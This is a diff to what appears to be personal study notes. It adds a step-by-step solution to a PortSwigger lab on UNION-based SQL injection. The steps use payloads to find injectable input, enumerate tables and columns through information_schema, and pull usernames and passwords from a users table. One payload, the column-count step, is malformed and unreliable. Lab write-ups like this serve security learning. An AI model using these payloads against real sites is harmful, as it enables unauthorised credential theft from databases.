@@ -156,6 +156,42 @@ To solve the lab, perform a [SQL injection UNION](https://portswigger.net/web-se
         ' union select null, @@version %23
         ```
 
+<details>
+<summary>
+
+### Practitioner [lab](https://portswigger.net/web-security/sql-injection/examining-the-database/lab-listing-database-contents-non-oracle):<br>SQL injection attack, listing the database contents on non-Oracle databases
+
+</summary>
+
+- Solution
+
+    1. Payload crafting: Finding out if injectable
+        ```
+        '  --
+        ```
+    2. Payload crafting: Find out how many columns
+        ```
+        ' union select, null null --
+        ```
+    3. Payload crafting: table_name from information_schema.tables.
+        ```
+        ' union select null, table_name from information_schema.tables --
+        ```
+    4. Payload crafting: Control f users to find users table. Find out the columns now
+        ```
+        ' union select null, column_name from information_schema.columns where table_name='users_ghghek'--
+        ```
+    5. Payload crafting: using the information revealed.
+        ```
+        ' union select username_hsdiwb, password_beeklh from users_ghghek--
+        ```
+
+> [NOTE]<br>
+> When making an SQL query using SINGLE quotes not double.<br>
+> Trying different both is encouraged though.
+
+</details>
+
 </details>
 
 > [!TIP]
